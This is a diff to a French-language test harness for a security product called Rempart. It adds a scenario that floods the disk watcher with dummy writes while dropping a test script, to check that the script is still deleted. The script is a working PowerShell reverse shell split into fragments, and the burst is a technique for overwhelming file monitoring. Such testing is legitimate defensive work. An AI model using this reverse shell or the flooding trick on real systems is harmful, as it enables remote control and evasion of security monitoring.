@@ -113,6 +113,7 @@ internal static class Program
 
         Run("FICHIER-TEST", "Fichier de test déposé dans Téléchargements", ScenarioTestFile);
         Run("SCRIPT-PIEGE", "Script de shell inversé déposé (jamais exécuté)", ScenarioScriptFile);
+        Run("SCRIPT-RAFALE", "Même script déposé pendant une rafale d'écritures", ScenarioScriptDuringBurst);
         Run("ARCHIVE-PIEGEE", "Archive ZIP contenant une menace", ScenarioArchive);
         Run("DOUBLE-EXTENSION", "Faux document « facture.pdf.exe »", ScenarioDoubleExtension);
         Run("USURPATION", "Faux svchost.exe lancé depuis Temp", ScenarioMasquerade);
@@ -236,15 +237,66 @@ internal static class Program
         return ExpectDeleted(path);
     }
 
+    private static string ReverseShellScript() => S("# Simulation Rempart LabSim : ce script n'est jamais exécuté.\r\n",
+        "$c = New-Object System.Net.Sockets.TCP", "Client('10.255.255.1',4444);$s = $c.Get", "Stream();",
+        "[byte[]]$b = 0..65535|%{0};while(($i = $s.Read($b, 0, $b.Length)) -ne 0){",
+        "$d = (New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o = (ie", "x $d 2>&1 | Out-String );}\r\n");
+
     private static (string, string, double?) ScenarioScriptFile()
     {
         string path = Path.Combine(Downloads(), $"rempart-lab-script-{Stamp()}.ps1");
-        string content = S("# Simulation Rempart LabSim : ce script n'est jamais exécuté.\r\n",
-            "$c = New-Object System.Net.Sockets.TCP", "Client('10.255.255.1',4444);$s = $c.Get", "Stream();",
-            "[byte[]]$b = 0..65535|%{0};while(($i = $s.Read($b, 0, $b.Length)) -ne 0){",
-            "$d = (New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o = (ie", "x $d 2>&1 | Out-String );}\r\n");
-        File.WriteAllText(path, content);
+        File.WriteAllText(path, ReverseShellScript());
         return ExpectDeleted(path);
+    }
+
+    /// <summary>
+    /// Des dizaines de milliers de petits fichiers bidons créés puis supprimés dans le dossier du banc (hors des zones à
+    /// risque, extension sans intérêt) font déborder la surveillance du disque, comme une installation ou un programme qui
+    /// noierait Rempart sous les écritures. Le script du scénario précédent est déposé dans Téléchargements en pleine rafale.
+    /// Au labo du 11/12, un débordement de ce genre avait laissé passer ce script.
+    /// </summary>
+    private static (string, string, double?) ScenarioScriptDuringBurst()
+    {
+        string burstDir = Path.Combine(BaseDir, "rafale");
+        Directory.CreateDirectory(burstDir);
+        using var stop = new CancellationTokenSource(TimeSpan.FromSeconds(25));
+        long operations = 0;
+        var writers = Enumerable.Range(0, 4).Select(w => Task.Run(() =>
+        {
+            byte[] data = new byte[16];
+            for (int i = 0; !stop.IsCancellationRequested; i++)
+            {
+                string file = Path.Combine(burstDir, $"r{w}-{i % 400}.rafale");
+                try
+                {
+                    File.WriteAllBytes(file, data);
+                    File.Delete(file);
+                    Interlocked.Increment(ref operations);
+                }
+                catch
+                {
+                    // fichier momentanément verrouillé : on passe au suivant
+                }
+            }
+        })).ToArray();
+
+        (string, string, double?) outcome;
+        try
+        {
+            Thread.Sleep(1500); // la rafale tourne déjà quand le script arrive
+            string path = Path.Combine(Downloads(), $"rempart-lab-rafale-{Stamp()}.ps1");
+            File.WriteAllText(path, ReverseShellScript());
+            outcome = ExpectDeleted(path);
+        }
+        finally
+        {
+            stop.Cancel();
+            Task.WaitAll(writers, TimeSpan.FromSeconds(30));
+            TryDeleteDirectory(burstDir);
+        }
+
+        long done = Interlocked.Read(ref operations);
+        return (outcome.Item1, $"{outcome.Item2} — {done:N0} fichiers bidons créés puis supprimés pendant l'essai", outcome.Item3);
     }
 
     private static (string, string, double?) ScenarioArchive()
@@ -786,7 +838,7 @@ internal static class Program
         var sb = new StringBuilder();
         sb.AppendLine($"Rempart LabSim — {DateTime.Now:dd/MM/yyyy HH:mm:ss} — {Environment.MachineName} — {Environment.OSVersion}");
         sb.AppendLine($"Pilote noyau : {_driverState ?? "non vérifié"}");
-        sb.AppendLine(final ? "Série complète." : $"Série EN COURS (ou interrompue) : {Results.Count}/12 scénarios exécutés.");
+        sb.AppendLine(final ? "Série complète." : $"Série EN COURS (ou interrompue) : {Results.Count}/13 scénarios exécutés.");
         sb.AppendLine();
         foreach (var r in Results)
         {
